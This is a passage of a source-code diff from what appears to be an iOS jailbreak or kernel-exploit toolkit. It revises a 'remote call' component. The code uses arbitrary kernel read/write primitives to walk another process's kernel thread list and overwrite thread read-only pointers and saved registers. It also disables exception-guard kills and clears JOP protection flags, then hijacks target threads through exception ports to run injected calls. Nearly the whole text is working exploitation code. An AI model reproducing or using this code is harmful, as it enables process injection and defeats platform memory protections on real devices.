-                printf("(rc) thread[%d]=0x%llx state=0x%x%s kstack=0x%llx%s active=0x%llx\n",
-                       i, (unsigned long long)scan, tstate,
-                       stateOk ? "" : "(read_fail)",
-                       (unsigned long long)kstack,
-                       kstackValid ? "" : "(invalid)",
-                       (unsigned long long)active);
+                printf("(rc) thread[%d]=0x%llx kstack=0x%llx%s active=0x%llx\n",
+                       i, (unsigned long long)scan, (unsigned long long)kstack,
+                       kstackValid ? "" : "(inactive)", (unsigned long long)active);
                 fflush(stdout);
                 validThreadCount++;
-                if (kstackValid && active == scan) {
+                if (rc_same_ptr(active, scan)) {
                     if (activeCandidateCount < 8) activeCandidates[activeCandidateCount++] = scan;
-                } else if (kstackValid && runnable) {
-                    if (candidateCount < 8) candidates[candidateCount++] = scan;
                 } else if (kstackValid) {
-                    if (anyCandidateCount < 4) anyCandidates[anyCandidateCount++] = scan;
+                    if (candidateCount < 8) candidates[candidateCount++] = scan;
+                } else if (anyCandidateCount < 8) {
+                    anyCandidates[anyCandidateCount++] = scan;
                 }
             }
         }
         uint64_t next = 0;
         if (!ds_kread64_checked(scan + off_thread_task_threads_next, &next)) break;
-        if (!rc_is_kernel_ptr(next) || next == scan || next == _taskAddr + off_task_threads_next) break;
+        if (!rc_is_kernel_ptr(next) || rc_same_ptr(next, scan) || rc_same_ptr(next, _taskAddr + off_task_threads_next)) break;
         scan = next;
     }
     uint64_t orderedCandidates[16];
@@ -2155,7 +2345,7 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
     printf("(rc) Valid threads: %d, injection candidates: %d\n", validThreadCount, candidateCount);
     fflush(stdout);
     if (candidateCount == 0) {
-        printf("(rc) no runnable target thread with valid kstack; aborting without TRO swap\n");
+        printf("(rc) no usable target thread; aborting without TRO swap\n");
         fflush(stdout);
         [self destroyRemoteCall];
         return -1;
@@ -2413,13 +2603,12 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
     }
     _firstExceptionPort = s->exPort;
 
-    _targetExcGuardOriginal = ds_kread32(_taskAddr + off_task_task_exc_guard);
-    _targetExcGuardSaved = true;
-    if (!rc_disable_excguard_kill_checked(_taskAddr)) {
+    if (!rc_excguard_acquire(_taskAddr, _pid, &_targetExcGuardOriginal)) {
         printf("(rc.term) disable exc_guard kill failed\n");
         [self destroyRemoteCall];
         return -1;
     }
+    _targetExcGuardSaved = true;
 
     void *dummyFunc = dlsym(RTLD_DEFAULT, "getpid");
     pthread_t dummyThread = NULL;
@@ -2467,17 +2656,27 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
     }
     uint64_t activeCands[8]; int activeN = 0;
     uint64_t runCands[8]; int runN = 0;
-    uint64_t waitCands[4]; int waitN = 0;
-    uint64_t anyCands[4]; int anyN = 0;
+    uint64_t anyCands[8]; int anyN = 0;
     uint64_t scan = firstThread;
     for (int i = 0; i < 64 && rc_is_kernel_ptr(scan); i++) {
+        if (rc_thread_is_blacklisted(scan)) {
+            uint64_t nextSkip = 0;
+            if (!ds_kread64_checked(scan + off_thread_task_threads_next, &nextSkip)) break;
+            if (!rc_is_kernel_ptr(nextSkip) || rc_same_ptr(nextSkip, scan) || rc_same_ptr(nextSkip, _taskAddr + off_task_threads_next)) break;
+            scan = nextSkip;
+            continue;
+        }
         uint64_t tro = thread_get_t_tro(scan);
         if (rc_is_kernel_ptr(tro)) {
             uint64_t ttask = 0;
-            if (ds_kread64_checked(tro + off_thread_ro_tro_task, &ttask) && ttask == _taskAddr) {
-                uint64_t stateQ = 0;
-                bool stateOk = ds_kread64_checked(scan + 0x1f0ULL, &stateQ);
-                uint32_t tstate = (uint32_t)stateQ;
+            if (ds_kread64_checked(tro + off_thread_ro_tro_task, &ttask) && rc_same_ptr(ttask, _taskAddr)) {
+                // iOS 27 machine.kstackptr is only populated for the thread
+                // currently owning a CPU stack (stack_handoff clears it on
+                // switch-out), and the old 0x1f0 state slot is not valid on
+                // iOS 27.  Never require kstack/state for candidate selection:
+                // any task-owned thread can be used to bootstrap the
+                // synthetic worker; prefer the active-on-CPU thread, then one
+                // with a live kstack, then the first task thread (main).
                 uint64_t kstack = 0;
                 bool kstackOk = thread_get_kstackptr_checked(scan, &kstack);
                 if (kstackOk && kstack == 0) {
@@ -2491,35 +2690,33 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
                 if (ds_kread64_checked(scan + rc_thread_cpu_offset(), &cpu) && rc_is_kernel_ptr(cpu)) {
                     ds_kread64_checked(cpu + 0x30ULL, &active);
                 }
-                bool kstackValid = kstackOk && rc_is_kernel_ptr(kstack);
-                bool runnable = stateOk && (tstate & 0x04) && !(tstate & (0x01 | 0x02 | 0x08 | 0x10 | 0x20 | 0x80));
                 uint64_t flagsQ = 0; ds_kread64_checked(scan + RC_TERM_THREAD_MACHINE_FLAGS, &flagsQ);
-                printf("(rc.term) thread[%d]=0x%llx state=0x%x kstack=0x%llx active=0x%llx flagsQ=0x%llx\n",
-                       i, (unsigned long long)scan, tstate, (unsigned long long)kstack,
-                       (unsigned long long)active, (unsigned long long)flagsQ);
+                uint32_t opt32 = off_thread_options ? ds_kread32(scan + off_thread_options) : 0;
+                bool inMachExc = (opt32 & 0x8000U) != 0;
+                bool kstackValid = kstackOk && rc_is_kernel_ptr(kstack);
+                printf("(rc.term) thread[%d]=0x%llx kstack=0x%llx active=0x%llx flagsQ=0x%llx opts=0x%x%s\n",
+                       i, (unsigned long long)scan, (unsigned long long)kstack,
+                       (unsigned long long)active, (unsigned long long)flagsQ,
+                       opt32, inMachExc ? " (in-mach-exception)" : "");
                 fflush(stdout);
-                // Prefer the active-on-CPU thread with a valid kstack even when
-                // the hardcoded state slot is wrong for this kernel; then
-                // runnable; then any thread with a valid kstack.
-                if (kstackValid && active == scan) {
-                    if (activeN < 8) activeCands[activeN++] = scan;
-                } else if (kstackValid && runnable) {
-                    if (runN < 8) runCands[runN++] = scan;
-                } else if (kstackValid) {
-                    if (anyN < 4) anyCands[anyN++] = scan;
-                } else if (i == 0 && !(tstate & (0x02 | 0x08 | 0x10 | 0x20 | 0x80)) && waitN < 4) {
-                    waitCands[waitN++] = scan;
+                if (!inMachExc) {
+                    if (rc_same_ptr(active, scan)) {
+                        if (activeN < 8) activeCands[activeN++] = scan;
+                    } else if (kstackValid) {
+                        if (runN < 8) runCands[runN++] = scan;
+                    } else if (anyN < 8) {
+                        anyCands[anyN++] = scan;
+                    }
                 }
             }
         }
         uint64_t next = 0;
         if (!ds_kread64_checked(scan + off_thread_task_threads_next, &next)) break;
-        if (!rc_is_kernel_ptr(next) || next == scan || next == _taskAddr + off_task_threads_next) break;
+        if (!rc_is_kernel_ptr(next) || rc_same_ptr(next, scan) || rc_same_ptr(next, _taskAddr + off_task_threads_next)) break;
         scan = next;
     }
     uint64_t target = activeN ? activeCands[0] :
-        (runN ? runCands[0] :
-         (anyN ? anyCands[0] : (waitN ? waitCands[0] : 0)));
+        (runN ? runCands[0] : (anyN ? anyCands[0] : 0));
     if (!target) {
         printf("(rc.term) no usable target thread; aborting before TRO swap\n");
         [self destroyRemoteCall];
@@ -2528,8 +2725,8 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
     uint64_t targetTro = thread_get_t_tro(target);
     s->thread = target;
     s->tro = targetTro;
-    printf("(rc.term) chosen thread=0x%llx tro=0x%llx activeN=%d runN=%d anyN=%d waitN=%d\n",
-           (unsigned long long)target, (unsigned long long)targetTro, activeN, runN, anyN, waitN);
+    printf("(rc.term) chosen thread=0x%llx tro=0x%llx activeN=%d runN=%d anyN=%d\n",
+           (unsigned long long)target, (unsigned long long)targetTro, activeN, runN, anyN);
     fflush(stdout);
 
     if (!rc_term_disable_user_jop(s, target)) {
@@ -2568,6 +2765,7 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
     excmsg firstExc;
     memset(&firstExc, 0, sizeof(firstExc));
     if (!waitexc(s->exPort, &firstExc, 10000, false)) {
+        rc_thread_blacklist(target);
         printf("(rc.term) failed to receive first guard exception\n");
         [self destroyRemoteCall];
         return -1;
@@ -2581,7 +2779,7 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
     // Consume/clear the guard AST + mach_exc_info now that the guard message
     // has been captured; otherwise the restored thread can take a second
     // guard exception as soon as it returns to user mode.
-    if (rc_is_kernel_ptr(target) && thread_get_task(target) == _taskAddr) clearguardexc(target);
+    if (rc_is_kernel_ptr(target) && rc_same_ptr(thread_get_task(target), _taskAddr)) clearguardexc(target);
     s->original = firstExc.threadState;
     s->haveOriginal = 1;
     s->pending = firstExc;
@@ -2628,7 +2826,13 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
     uint64_t exitFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "pthread_exit");
     uint64_t termFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "thread_terminate");
     uint64_t startFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getpid");
-    if (createFn && machThreadFn && resumeFn && startFn && _trojanMem) {
+    int skipSynthetic = g_rc_disable_synthetic_next;
+    g_rc_disable_synthetic_next = 0;
+    if (skipSynthetic) {
+        printf("(rc.term) synthetic switch disabled for this init; using original target thread\n");
+        fflush(stdout);
+    }
+    if (!skipSynthetic && createFn && machThreadFn && resumeFn && startFn && _trojanMem) {
         uint64_t before[128];
         int nbefore = rc_term_snapshot_threads(_taskAddr, before, 128);
         uint64_t cargs[4] = { _trojanMem + 0x100, 0, nativestrip(startFn), 0 };
@@ -2637,16 +2841,19 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
                (unsigned long long)cret, nbefore);
         fflush(stdout);
         if (cret == 0) {
-            uint64_t synth = rc_term_find_new_thread(_taskAddr, before, nbefore);
             uint64_t pthreadVal = [self remoteRead64From:_trojanMem + 0x100];
             uint64_t synthPort = 0;
             if (pthreadVal) {
                 uint64_t pargs[1] = { pthreadVal };
                 synthPort = rc_term_session_call(s, machThreadFn, pargs, 1, NULL, 0, 10000);
             }
-            if (!synth && synthPort) {
-                synth = rc_task_get_ipc_port_kobject(_taskAddr, (mach_port_t)synthPort);
-            }
+            // Resolve the exact new pthread's kernel thread object from its
+            // Mach port first.  The snapshot diff is only a fallback: another
+            // target thread can spawn between the two snapshots, which made
+            // the guard land on the wrong thread and the synthetic switch
+            // time out (synthetic=0 on iPhone14 Pro 27.2.1, #99).
+            uint64_t synth = synthPort ? rc_task_get_ipc_port_kobject(_taskAddr, (mach_port_t)synthPort) : 0;
+            if (!rc_is_kernel_ptr(synth)) synth = rc_term_find_new_thread(_taskAddr, before, nbefore);
             printf("(rc.term) synthetic thread=0x%llx port=0x%llx pthread=0x%llx\n",
                    (unsigned long long)synth, (unsigned long long)synthPort,
                    (unsigned long long)pthreadVal);
@@ -2678,18 +2885,18 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
                     memset(&synthExc, 0, sizeof(synthExc));
                     memset(&origReturn, 0, sizeof(origReturn));
                     BOOL both = rc_term_resume_synthetic(s, resumeFn, synthPort,
-                                                         &synthExc, &origReturn, 10000) ? YES : NO;
+                                                         &synthExc, &origReturn, 4000) ? YES : NO;
                     printf("(rc.term) synthetic resume both=%d\n", both ? 1 : 0);
                     fflush(stdout);
                     if (both) {
                         // Clear the synthetic thread's guard state while it
                         // is parked (its guard message is already captured).
-                        if (rc_is_kernel_ptr(synth) && thread_get_task(synth) == _taskAddr) clearguardexc(synth);
+                        if (rc_is_kernel_ptr(synth) && rc_same_ptr(thread_get_task(synth), _taskAddr)) clearguardexc(synth);
                         // Synthetic worker is parked. Clear the original
                         // thread's guard AST/mach_exc_info BEFORE replying
                         // with its original state, or it will immediately
                         // take a second guard exception on return to user.
-                        if (rc_is_kernel_ptr(origThread) && thread_get_task(origThread) == _taskAddr) clearguardexc(origThread);
+                        if (rc_is_kernel_ptr(origThread) && rc_same_ptr(thread_get_task(origThread), _taskAddr)) clearguardexc(origThread);
                         BOOL restored = NO;
                         if (s->havePending && rc_term_clear_in_mach_exception(origThread)) {
                             restored = statereply(&s->pending, &s->original) ? YES : NO;
@@ -2722,10 +2929,26 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
                                    (unsigned long long)synth,
                                    (unsigned long long)s->original.__pc);
                             fflush(stdout);
-                            // Defer clearing the original thread's exception
-                            // actions until destroy (the port stays alive
-                            // for the session; clear happens before it dies).
-                            printf("(rc.term) original thread actions clear deferred\n");
+                            // Restore the original thread completely once its
+                            // exception reply has settled.  Leaving the
+                            // original (often main) thread with the JOP
+                            // disable bit or our exception action attached
+                            // for the whole session can wedge its user-mode
+                            // run loop / performSelectorOnMainThread.
+                            usleep(100000);
+                            if (rc_term_task_has_thread(_taskAddr, origThread)) {
+                                if (s->origJopSaved) {
+                                    (void)ds_kwrite64_exact(origThread + RC_TERM_THREAD_MACHINE_FLAGS,
+                                                              s->origJopOriginal);
+                                    s->origJopSaved = 0;
+                                }
+                                if (!s->origActionsCleared &&
+                                    [self setExceptionPortOnThread:0 forThread:origThread useMigFilterBypass:NO]) {
+                                    s->origActionsCleared = 1;
+                                }
+                            }
+                            printf("(rc.term) original thread restored jopCleared=%d actionsCleared=%d\n",
+                                   s->origJopSaved ? 0 : 1, s->origActionsCleared);
                             fflush(stdout);
                         } else {
                             printf("(rc.term) synthetic switch: original thread restore FAILED\n");
@@ -2737,12 +2960,12 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
                            portOk, jopOk, guardOk);
                     fflush(stdout);
                     if (synthJopSaved && rc_term_task_has_thread(_taskAddr, synth)) {
-                        ds_kwrite64_checked(synth + RC_TERM_THREAD_MACHINE_FLAGS, synthJopOrig);
+                        ds_kwrite64_exact(synth + RC_TERM_THREAD_MACHINE_FLAGS, synthJopOrig);
                     }
                     if (portOk && rc_term_task_has_thread(_taskAddr, synth)) {
                         [self setExceptionPortOnThread:0 forThread:synth useMigFilterBypass:NO];
                     }
-                    if (rc_is_kernel_ptr(synth) && thread_get_task(synth) == _taskAddr) clearguardexc(synth);
+                    if (rc_is_kernel_ptr(synth) && rc_same_ptr(thread_get_task(synth), _taskAddr)) clearguardexc(synth);
                     // If the synthetic thread was resumed but did not park,
                     // terminate it through the still-live original session.
                     if (termFn && synthPort && rc_term_task_has_thread(_taskAddr, synth)) {
@@ -4285,7 +4508,7 @@ static const char *rc_ios16_pacia_mode_name(int mode) {
                i, savedX27Addr, savedX27Before, _dummyThreadTro, targetTro);
         BOOL savedX27Matched = rc_kernel_ptr_matches(savedX27Before, _dummyThreadTro);
         if (savedX27Matched) {
-            ds_kwrite64(savedX27Addr, targetTro);
+            ds_kwrite64_exact(savedX27Addr, targetTro);
         }
         uint64_t savedX27After = ds_kread64(savedX27Addr);
         RC_IOS16_DEBUG_LOG("(rc.iOS16) saved-x27 TRO replace addr=0x%llx before=0x%llx matched=%d after=0x%llx\n",
@@ -4384,7 +4607,8 @@ static const char *rc_ios16_pacia_mode_name(int mode) {
         printf("(rc) Unable to find process: %s\n", process);
         return -1;
     }
-    printf("(rc) process: %s, pid: %u\n",  process, ds_kread32(procAddr + off_proc_p_pid));
+    _pid = (int)ds_kread32(procAddr + off_proc_p_pid);
+    printf("(rc) process: %s, pid: %d\n",  process, _pid);
     _taskAddr = proc_task(procAddr);
     if (!_taskAddr) {
         return -1;
@@ -4400,11 +4624,12 @@ static const char *rc_ios16_pacia_mode_name(int mode) {
         return -1;
     }
 
-    if (!rc_disable_excguard_kill_checked(_taskAddr)) {
+    if (!rc_excguard_acquire(_taskAddr, _pid, &_targetExcGuardOriginal)) {
         mach_port_destruct(mach_task_self_, firstExceptionPort, 0, 0);
         mach_port_destruct(mach_task_self_, secondExceptionPort, 0, 0);
         return -1;
     }
+    _targetExcGuardSaved = true;
 
     mach_exception_code_t guardCode = 0;
     EXC_GUARD_ENCODE_TYPE(guardCode, GUARD_TYPE_MACH_PORT);
@@ -4514,7 +4739,7 @@ static const char *rc_ios16_pacia_mode_name(int mode) {
 
             while (scanThread && scanned < RC_IOS16_MAX_THREAD_CANDIDATES) {
                 uint64_t scanTask = thread_get_task(scanThread);
-                if (scanTask != _taskAddr) {
+                if (!rc_same_ptr(scanTask, _taskAddr)) {
                     break;
                 }
 
@@ -4668,7 +4893,7 @@ static const char *rc_ios16_pacia_mode_name(int mode) {
             break;
         }
 
-        if (task == _taskAddr) {
+        if (rc_same_ptr(task, _taskAddr)) {
             rc_ios16_log_thread_machine_probe(currThread, "candidate");
             uint64_t candidateKstack = thread_get_kstackptr(currThread);
             uint64_t candidateCpuData = rc_ios16_thread_cpu_datap(currThread);
